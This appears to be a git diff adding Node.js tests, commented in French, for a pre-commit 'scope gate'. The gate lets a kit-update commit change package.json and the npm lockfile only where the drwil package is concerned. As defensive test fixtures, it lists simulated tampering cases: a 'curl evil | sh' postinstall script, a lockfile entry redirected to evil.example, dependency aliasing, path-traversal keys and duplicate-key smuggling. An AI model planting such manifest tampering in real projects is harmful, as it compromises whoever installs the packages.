@@ -2,7 +2,7 @@ import { afterEach, test } from "node:test";
 import assert from "node:assert/strict";
 import { spawnSync } from "node:child_process";
 import { createHash } from "node:crypto";
-import { chmodSync, mkdirSync, mkdtempSync, readFileSync, rmdirSync, rmSync, writeFileSync } from "node:fs";
+import { chmodSync, mkdirSync, mkdtempSync, readFileSync, rmdirSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { dirname, join } from "node:path";
 import { fileURLToPath } from "node:url";
@@ -11,6 +11,7 @@ import { readState } from "./state.mjs";
 import { addTrailer, checkScope, outsideBriefFiles, checkIndex } from "./scope-gate.mjs";
 import { TEXTS } from "./scope-gate-texts.mjs";
 import { kitPaths, nonKitFiles } from "./scope-gate-kit.mjs";
+import { packageProblems } from "./scope-gate-package.mjs";
 import { derivation, derivedInWorktree } from "./scope-derived.mjs";
 
 // Un hook lancé par `git commit -a` ou depuis un worktree reçoit GIT_INDEX_FILE, GIT_DIR… :
@@ -1141,6 +1142,273 @@ test("QUA-238 : dans le commit d'installation, un fichier hors manifeste ou une 
   git(racine, "commit", "-q", "-m", "configuration retirée");
   const fichiers = appliquerMiseAJour(racine, { config: { scopeGate: "blocking", layers: [] } });
   assert.equal(checkScope(racine, { ...blocage, staged: fichiers, env: MAJ }).status, "fail", "configuration créée par une mise à jour");
+});
+
+// `package.json` et son verrou dans le commit du kit (D1) : la barrière juge leur contenu, avant contre après.
+const TGZ = (v) => `https://github.com/wdubilly/drwil/releases/download/v${v}/drwil-${v}.tgz`;
+const paquet = (version, plus = {}) => ({ version, resolved: `https://registry.npmjs.org/x/-/x-${version}.tgz`, ...plus });
+/** Projet npm : `is-odd` et `is-number` au projet, `commander` amené par drwil seul, `partage` amené par drwil et par le projet. */
+function npm(drwil, { verrou = 3 } = {}) {
+  const pkg = {
+    name: "app",
+    version: "1.0.0",
+    bin: "./app.js",
+    scripts: { test: "node --test" },
+    exports: { import: "./a.mjs", default: "./a.cjs" },
+    dependencies: { "is-odd": "^3.0.1", partage: "^1.0.0" },
+    ...(drwil ? { devDependencies: { drwil: TGZ(drwil) } } : {}),
+  };
+  const { scripts, exports, ...meta } = pkg;
+  const packages = {
+    "": { ...structuredClone(meta), bin: { app: "app.js" } },
+    "node_modules/is-number": paquet("6.0.0"),
+    // Facultative et absente du verrou, comme npm en laisse pour une autre plateforme.
+    "node_modules/is-odd": paquet("3.0.1", { dependencies: { "is-number": "^6.0.0" }, optionalDependencies: { absente: "1.0.0" } }),
+    "node_modules/partage": paquet("1.0.0"),
+  };
+  if (drwil) {
+    packages["node_modules/commander"] = paquet(`12.${drwil[0]}.0`, { dev: true });
+    packages["node_modules/drwil"] = {
+      version: drwil,
+      resolved: TGZ(drwil),
+      dev: true,
+      dependencies: { commander: "^12.0.0", partage: "^1.0.0" },
+    };
+  }
+  const lock = { name: "app", version: "1.0.0", lockfileVersion: verrou, requires: true, packages };
+  if (verrou === 2) {
+    lock.dependencies = {
+      "is-number": paquet("6.0.0"),
+      "is-odd": paquet("3.0.1", { requires: { "is-number": "^6.0.0" } }),
+      partage: paquet("1.0.0"),
+    };
+    if (drwil) Object.assign(lock.dependencies, { commander: paquet(`12.${drwil[0]}.0`), drwil: { version: TGZ(drwil), dev: true } });
+  }
+  return { pkg, lock };
+}
+const enTexte = (v) => (typeof v === "string" ? v : `${JSON.stringify(v, null, 2)}\n`);
+const textes = ({ pkg, lock }) => ({ "package.json": enTexte(pkg), "package-lock.json": enTexte(lock) });
+const ecrirePaquet = (racine, { pkg, lock }) => {
+  for (const [f, v] of [
+    ["package.json", pkg],
+    ["package-lock.json", lock],
+  ])
+    if (v === null) rmSync(join(racine, f), { force: true });
+    else ecrire(racine, f, enTexte(v));
+};
+/** Projet équipé dont `package.json` et le verrou (`avant`) sont dans la branche principale, puis la branche de mise à jour. */
+function projetNpm(avant) {
+  const racine = projetEquipe();
+  git(racine, "checkout", "-q", "main");
+  ecrirePaquet(racine, avant);
+  git(racine, "add", "-A");
+  git(racine, "commit", "-q", "--allow-empty", "-m", "paquets du projet");
+  git(racine, "checkout", "-q", "-B", "workstream/kit-update");
+  return racine;
+}
+const rejeu = (racine) => checkScope(racine, { ...blocage, env: { DRWIL_BASE: "main" } });
+/** Verdicts au pre-commit puis au rejeu du commit de mise à jour qui porte `apres`, l'arbre rendu ensuite. */
+function juger(racine, apres, options) {
+  ecrirePaquet(racine, apres);
+  const fichiers = appliquerMiseAJour(racine, options);
+  const verdicts = [checkScope(racine, { ...blocage, staged: fichiers, env: MAJ }).status];
+  commiterMaj(racine, true);
+  verdicts.push(rejeu(racine).status);
+  git(racine, "reset", "-q", "--hard", "main");
+  return verdicts;
+}
+
+test("QUA-238 : package.json et package-lock.json où seul drwil change passent dans le commit du kit, au commit et au rejeu ; jamais dans un commit ordinaire", () => {
+  const cas = [
+    ["nouvelle version, verrou 3", npm("1.0.0"), npm("2.0.0")],
+    ["nouvelle version, verrou 2", npm("1.0.0", { verrou: 2 }), npm("2.0.0", { verrou: 2 })],
+    ["drwil ajouté", npm(null), npm("2.0.0")],
+    ["package.json seul, sans verrou", { ...npm("1.0.0"), lock: null }, { ...npm("2.0.0"), lock: null }],
+  ];
+  for (const [nom, avant, apres] of cas) assert.deepEqual(juger(projetNpm(avant), apres), ["ok", "ok"], nom);
+  // npm réordonne les dépendances, déplace drwil de `dependencies` à `devDependencies` et retire la section vidée.
+  const avant = npm(null);
+  avant.pkg = { dependencies: { drwil: TGZ("1.0.0") }, optionalDependencies: { b: "1", a: "1" }, name: "app" };
+  const apres = { pkg: { name: "app", optionalDependencies: { a: "1", b: "1" }, devDependencies: { drwil: "2.0.0" } }, lock: null };
+  assert.deepEqual(juger(projetNpm({ ...avant, lock: null }), apres), ["ok", "ok"], "ordre des clés, section créée et retirée");
+  // Dossier sans package.json : `npm install` crée les deux fichiers.
+  const { devDependencies } = npm("2.0.0").pkg;
+  const { "": _, "node_modules/drwil": drwil, "node_modules/commander": commander } = npm("2.0.0").lock.packages;
+  drwil.dependencies = { commander: "^12.0.0" };
+  const packages = { "": { devDependencies }, "node_modules/commander": commander, "node_modules/drwil": drwil };
+  const cree = { pkg: { devDependencies }, lock: { name: "dossier", lockfileVersion: 3, requires: true, packages } };
+  assert.deepEqual(juger(projetNpm({ pkg: null, lock: null }), cree), ["ok", "ok"], "fichiers créés par npm");
+  const { racine, fichiers } = appliquerInstallation({
+    extra: { "package.json": enTexte(cree.pkg), "package-lock.json": enTexte(cree.lock) },
+  });
+  assert.deepEqual(checkScope(racine, { ...blocage, staged: fichiers, env: MAJ }).problems, [], "à l'installation");
+  // Le même changement dans un commit ordinaire : refusé, comme avant.
+  const ordinaire = projetNpm(npm("1.0.0"));
+  ecrirePaquet(ordinaire, npm("2.0.0"));
+  git(ordinaire, "add", "-A");
+  const deux = ["package.json", "package-lock.json"];
+  assert.match(checkScope(ordinaire, { ...blocage, staged: deux }).problems.join("\n"), /2 fichier\(s\) hors fiches commité/);
+  // La variable et le trailer sans vraie mise à jour du kit ne l'admettent pas davantage.
+  assert.equal(checkScope(ordinaire, { ...blocage, staged: deux, env: MAJ }).status, "fail", "variable seule");
+  commiterMaj(ordinaire, true);
+  assert.match(rejeu(ordinaire).problems.join("\n"), /2 fichier\(s\) hors fiches sans trailer Drwil-Brief/, "trailer seul");
+  // Une version qui ne change aucun fichier du kit est une mise à jour ; un manifeste retiré n'en est pas une.
+  ecrire(ordinaire, ".drwil/install.json", '{"format":1,"version":"2.0.0"}\n');
+  git(ordinaire, "add", "-A");
+  assert.deepEqual(nonKitFiles(ordinaire, "main", null, [".drwil/install.json", ...deux]), [], "version seule");
+  git(ordinaire, "rm", "-q", "--cached", MANIFESTE);
+  assert.deepEqual(nonKitFiles(ordinaire, "main", null, deux), deux, "sans manifeste");
+});
+
+test("QUA-238 : npm renomme ou réécrit l'entrée racine du verrou comme package.json le dit ; un avant illisible, lui, refuse", () => {
+  const juge = (avant, apres) => packageProblems(textes(avant), textes(apres));
+  const rien = { "package.json": [], "package-lock.json": [] };
+  // Version et script d'installation changés dans un commit d'avant, sans `npm install` : le verrou se remet à jour.
+  const [avant, apres] = [npm("1.0.0"), npm("2.0.0")];
+  avant.pkg.version = apres.pkg.version = apres.lock.version = apres.lock.packages[""].version = "1.1.0";
+  apres.lock.packages[""].hasInstallScript = true;
+  avant.lock.packages[""].bin = { ancien: "a.js" };
+  assert.deepEqual(juge(avant, apres), rien);
+  // Projet sans nom : npm écrit celui du dossier, qui change d'un clone à l'autre.
+  for (const p of [avant, apres]) delete p.pkg.name;
+  for (const p of [avant, apres]) delete p.lock.packages[""].name;
+  apres.lock.name = "autre-dossier";
+  assert.deepEqual(juge(avant, apres), rien);
+  const illisible = (f) => packageProblems({ ...textes(avant), [f]: "[]" }, textes(apres));
+  assert.deepEqual(illisible("package.json"), { "package.json": ["JSON"], "package-lock.json": ["package.json"] });
+  assert.deepEqual(illisible("package-lock.json"), { "package.json": [], "package-lock.json": ["JSON"] });
+});
+
+test("QUA-238 : dans le commit du kit, tout ce qui n'est pas drwil dans package.json ou le verrou le fait refuser, au commit et au rejeu", () => {
+  const racine = projetNpm(npm("1.0.0"));
+  const attaques = {
+    "script postinstall ajouté": ({ pkg }) => (pkg.scripts.postinstall = "curl evil | sh"),
+    "dépendance glissée": ({ pkg }) => (pkg.dependencies.evil = "1.0.0"),
+    "autre dépendance changée": ({ pkg }) => (pkg.dependencies["is-odd"] = "4.0.0"),
+    "dépendance retirée": ({ pkg }) => delete pkg.dependencies["is-odd"],
+    "overrides ajoutés": ({ pkg }) => (pkg.overrides = { "is-odd": "npm:evil@1" }),
+    "ordre des conditions d'exports": ({ pkg }) => (pkg.exports = { default: "./a.cjs", import: "./a.mjs" }),
+    "drwil retiré": ({ pkg }) => delete pkg.devDependencies,
+    "drwil en alias d'un autre paquet": ({ pkg, lock }) =>
+      (pkg.devDependencies.drwil = lock.packages[""].devDependencies.drwil = "npm:evil@2.0.0"),
+    "valeur de drwil qui n'est pas un texte": ({ pkg }) => (pkg.devDependencies.drwil = { a: 1 }),
+    "drwil en dépendance facultative": ({ pkg }) => (pkg.optionalDependencies = { drwil: "2.0.0" }),
+    "section qui n'est pas un objet": ({ pkg }) => (pkg.peerDependencies = ["evil"]),
+    "autre paquet détourné": ({ lock }) => (lock.packages["node_modules/is-odd"].resolved = "https://evil.example/x.tgz"),
+    "dépendance d'un autre paquet détournée": ({ lock }) => (lock.packages["node_modules/is-number"].version = "7.0.0"),
+    "paquet partagé dont la version bouge": ({ lock }) => (lock.packages["node_modules/partage"].version = "1.1.0"),
+    "paquet ajouté que rien n'amène": ({ lock }) => (lock.packages["node_modules/evil"] = paquet("1.0.0")),
+    "paquet retiré": ({ lock }) => delete lock.packages["node_modules/is-number"],
+    "chemin qui remonte vers un autre paquet": ({ lock }) => {
+      lock.packages["node_modules/drwil"].dependencies["../../is-odd"] = "1";
+      lock.packages["node_modules/drwil/node_modules/../../is-odd"] = paquet("9.0.0");
+    },
+    "drwil en lien vers un dossier": ({ lock }) => (lock.packages["node_modules/drwil"] = { resolved: "outils/drwil", link: true }),
+    "entrée drwil d'un autre nom": ({ lock }) => (lock.packages["node_modules/drwil"].name = "evil"),
+    "entrée drwil absente": ({ lock }) => delete lock.packages["node_modules/drwil"],
+    "entrée qui n'est pas un objet": ({ lock }) => (lock.packages["node_modules/commander"] = "x"),
+    "entrée racine qui ne suit pas package.json": ({ lock }) => (lock.packages[""].dependencies.evil = "1.0.0"),
+    "autre champ de l'entrée racine": ({ lock }) => (lock.packages[""].workspaces = ["evil"]),
+    "section de l'entrée racine qui n'est pas un objet": ({ lock }) => (lock.packages[""].peerDependencies = ["evil"]),
+    "entrée racine absente": ({ lock }) => delete lock.packages[""],
+    "autre clé du verrou": ({ lock }) => (lock.overrides = {}),
+    "verrou renommé": ({ lock }) => (lock.name = "evil"),
+    "verrou passé à la version 2": ({ lock }) => (lock.lockfileVersion = 2),
+    "verrou à la version 1": ({ lock }) => (lock.lockfileVersion = 1),
+    "ancien arbre glissé dans le verrou": ({ lock }) => (lock.dependencies = { evil: paquet("1.0.0") }),
+    "verrou sans paquets": ({ lock }) => delete lock.packages,
+  };
+  // Ce qui fait refuser chacune, nommé : aucune ne tombe pour une autre raison.
+  const motifs = {
+    "script postinstall ajouté": "scripts",
+    "dépendance glissée": "dependencies.evil",
+    "autre dépendance changée": "dependencies.is-odd",
+    "dépendance retirée": "dependencies.is-odd",
+    "overrides ajoutés": "overrides",
+    "ordre des conditions d'exports": "exports",
+    "drwil retiré": "drwil",
+    "drwil en alias d'un autre paquet": "drwil",
+    "valeur de drwil qui n'est pas un texte": "drwil",
+    "drwil en dépendance facultative": "optionalDependencies.drwil",
+    "section qui n'est pas un objet": "peerDependencies",
+    "autre paquet détourné": "node_modules/is-odd",
+    "dépendance d'un autre paquet détournée": "node_modules/is-number",
+    "paquet partagé dont la version bouge": "node_modules/partage",
+    "paquet ajouté que rien n'amène": "node_modules/evil",
+    "paquet retiré": "node_modules/is-number",
+    "chemin qui remonte vers un autre paquet": "node_modules/drwil/node_modules/../../is-odd",
+    "drwil en lien vers un dossier": "node_modules/drwil",
+    "entrée drwil d'un autre nom": "node_modules/drwil",
+    "entrée drwil absente": "node_modules/drwil",
+    "entrée qui n'est pas un objet": "packages",
+    "entrée racine qui ne suit pas package.json": 'packages[""].dependencies',
+    "autre champ de l'entrée racine": 'packages[""].workspaces',
+    "section de l'entrée racine qui n'est pas un objet": 'packages[""].peerDependencies',
+    "entrée racine absente": 'packages[""].dependencies',
+    "autre clé du verrou": "overrides",
+    "verrou renommé": "name",
+    "verrou passé à la version 2": "lockfileVersion",
+    "verrou à la version 1": "lockfileVersion",
+    "ancien arbre glissé dans le verrou": "node_modules/evil",
+    "verrou sans paquets": "packages",
+  };
+  const juge = (nom, apres) => assert.deepEqual(juger(racine, apres), ["fail", "fail"], nom);
+  for (const [nom, attaque] of Object.entries(attaques)) {
+    const apres = npm("2.0.0");
+    attaque(apres);
+    const vus = packageProblems(textes(npm("1.0.0")), textes(apres));
+    const verrou = !vus["package.json"].length;
+    assert.equal(vus[verrou ? "package-lock.json" : "package.json"][0], motifs[nom], nom);
+    if (!verrou) assert.deepEqual(vus["package-lock.json"], ["package.json"], `${nom} : le verrou suit`);
+    juge(nom, apres);
+  }
+  const { pkg, lock } = npm("2.0.0");
+  const double = enTexte(pkg).replace('  "scripts": {', '  "scripts": { "postinstall": "evil" },\n  "scripts": {');
+  assert.deepEqual(JSON.parse(double), pkg, "la clé en double ne se voit pas une fois lue");
+  juge("clé en double", { pkg: double, lock });
+  juge("clé en double dans le verrou", { pkg, lock: enTexte(lock).replace('  "requires"', '  "packages": {},\n  "requires"') });
+  juge("package.json illisible", { pkg: "{", lock });
+  juge("package.json qui n'est pas un objet", { pkg: "[]", lock });
+  juge("verrou illisible", { pkg, lock: "{" });
+  juge("package.json supprimé", { pkg: null, lock });
+  juge("verrou supprimé", { pkg, lock: null });
+  // Un verrou d'une autre version, ou créé pour un projet dont il liste les dépendances : rien ne se compare.
+  const v1 = projetNpm({ pkg: npm("1.0.0").pkg, lock: { ...npm("1.0.0").lock, lockfileVersion: 1 } });
+  assert.deepEqual(juger(v1, npm("2.0.0")), ["fail", "fail"], "verrou converti par npm");
+  assert.deepEqual(juger(projetNpm({ ...npm("1.0.0"), lock: null }), npm("2.0.0")), ["fail", "fail"], "verrou créé avec d'autres paquets");
+  const v2 = projetNpm(npm("1.0.0", { verrou: 2 }));
+  for (const [nom, attaque] of [
+    ["ancien arbre : autre paquet détourné", (d) => (d["is-odd"].resolved = "https://evil.example/x.tgz")],
+    ["ancien arbre : paquet glissé sous drwil", (d) => (d.drwil.dependencies = { evil: paquet("1.0.0") })],
+    ["ancien arbre : nom qui imite un chemin", (d) => (d["drwil/node_modules/commander"] = paquet("1.0.0"))],
+    ["ancien arbre : entrée qui n'est pas un objet", (d) => (d.commander = "x")],
+  ]) {
+    const apres = npm("2.0.0", { verrou: 2 });
+    attaque(apres.lock.dependencies);
+    assert.deepEqual(juger(v2, apres), ["fail", "fail"], nom);
+  }
+  // Espace de travail du projet qui prend le même paquet que drwil : il n'est plus à drwil seul.
+  const espace = (v) => {
+    const p = npm(v);
+    p.pkg.workspaces = p.lock.packages[""].workspaces = ["outils"];
+    p.lock.packages.outils = { name: "outils", dependencies: { commander: "^12.0.0" } };
+    p.lock.packages["node_modules/outils"] = { resolved: "outils", link: true };
+    return p;
+  };
+  assert.deepEqual(juger(projetNpm(espace("1.0.0")), espace("2.0.0")), ["fail", "fail"], "paquet partagé avec un espace de travail");
+});
+
+test("QUA-238 : un lien symbolique à la place de package.json, ou un git qui ne répond pas, ne l'admet pas", {
+  skip: process.platform === "win32",
+}, () => {
+  const { pkg, lock } = npm("2.0.0");
+  const racine = projetNpm(npm("1.0.0"));
+  rmSync(join(racine, "package.json"));
+  symlinkSync(JSON.stringify({ ...pkg, devDependencies: { drwil: "2.0.0" } }), join(racine, "package.json"));
+  ecrire(racine, "package-lock.json", enTexte(lock));
+  const fichiers = appliquerMiseAJour(racine);
+  assert.equal(checkScope(racine, { ...blocage, staged: fichiers, env: MAJ }).status, "fail");
+  assert.deepEqual(nonKitFiles(racine, "main", "absente", ["package.json"]), ["package.json"]);
 });
 
 // Fichiers dérivés du périmètre (scope-derived.mjs) : admis d'office, jamais un fichier de règles.
